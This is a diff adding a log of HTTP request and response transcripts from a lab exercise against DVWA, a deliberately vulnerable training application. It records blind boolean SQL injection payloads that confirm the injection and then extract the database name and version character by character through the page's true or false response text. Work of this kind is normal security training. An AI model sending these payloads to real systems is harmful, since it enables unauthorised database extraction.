@@ -1,0 +1,266 @@
+DVWA SQLi (Blind) MEDIUM — successful payload transcripts
+Captured 2026-08-17 from Kali via Burp proxy ([REDACTED_INTERNAL_IP]:8080).
+Each block: verbatim request (line, headers, urlencoded body) + verbatim
+response headers + the boolean-oracle line from the response body.
+Full request/response pairs also recorded in Burp proxy history.
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+1%3D1&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:50 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=100
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+1%3D2&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:50 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4847
+Keep-Alive: timeout=5, max=98
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID is MISSING from the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+LENGTH%28DATABASE%28%29%29%3D4&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:51 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=96
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+ASCII%28SUBSTRING%28DATABASE%28%29%2C1%2C1%29%29%3D100&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:51 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=94
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+ASCII%28SUBSTRING%28DATABASE%28%29%2C2%2C1%29%29%3D118&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:51 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=92
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+ASCII%28SUBSTRING%28DATABASE%28%29%2C3%2C1%29%29%3D119&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:51 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=90
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+ASCII%28SUBSTRING%28DATABASE%28%29%2C4%2C1%29%29%3D97&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:51 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=88
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+LENGTH%28%40%40version%29%3D15&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:51 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=86
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
+
+=================================================================
+### REQUEST (verbatim, sent from Kali via Burp proxy [REDACTED_INTERNAL_IP]:8080)
+=================================================================
+POST /dvwa/vulnerabilities/sqli_blind/ HTTP/1.1
+Host: [REDACTED_INTERNAL_IP]
+User-Agent: curl/8.x
+Cookie: security=medium; PHPSESSID=2ucsui7lha4ah1fpg378oepg61
+Content-Type: application/x-www-form-urlencoded
+
+id=1+AND+ASCII%28SUBSTRING%28%40%40version%2C1%2C1%29%29%3D49&Submit=Submit
+
+-----------------------------------------------------------------
+### RESPONSE (verbatim headers + oracle line)
+-----------------------------------------------------------------
+HTTP/1.1 200 OK
+Date: Mon, 17 Aug 2026 13:19:51 GMT
+Server: Apache/2.4.58 (Win64) OpenSSL/3.1.3 PHP/8.2.12
+X-Powered-By: PHP/8.2.12
+Expires: Tue, 23 Jun 2009 12:00:00 GMT
+Cache-Control: no-cache, must-revalidate
+Pragma: no-cache
+Content-Length: 4841
+Keep-Alive: timeout=5, max=84
+Connection: Keep-Alive
+Content-Type: text/html;charset=utf-8
+
+[... HTML body ...]
+BODY ORACLE: <pre>User ID exists in the database.</pre>
